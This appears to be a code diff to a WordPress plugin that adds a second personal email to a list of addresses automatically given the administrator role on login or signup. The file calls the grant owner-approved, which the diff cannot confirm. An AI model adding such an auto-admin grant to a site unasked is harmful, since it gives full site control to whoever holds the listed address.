@@ -2,7 +2,7 @@
 /* Owner-approved extra administrators (by email). They get the same admin role as the site owner,
    as soon as an account with that email exists, logs in or signs up (Google login included). */
 if (!defined('ABSPATH')) exit;
-function eh_extra_admin_emails() { return ['iamshashwattiwari@gmail.com']; }
+function eh_extra_admin_emails() { return ['iamshashwattiwari@gmail.com', 'st197972@gmail.com']; }
 function eh_extra_admin_apply($u) {
     if (!$u instanceof WP_User || !$u->exists()) return;
     if (in_array(strtolower($u->user_email), eh_extra_admin_emails(), true) && !in_array('administrator', (array) $u->roles, true)) $u->set_role('administrator');
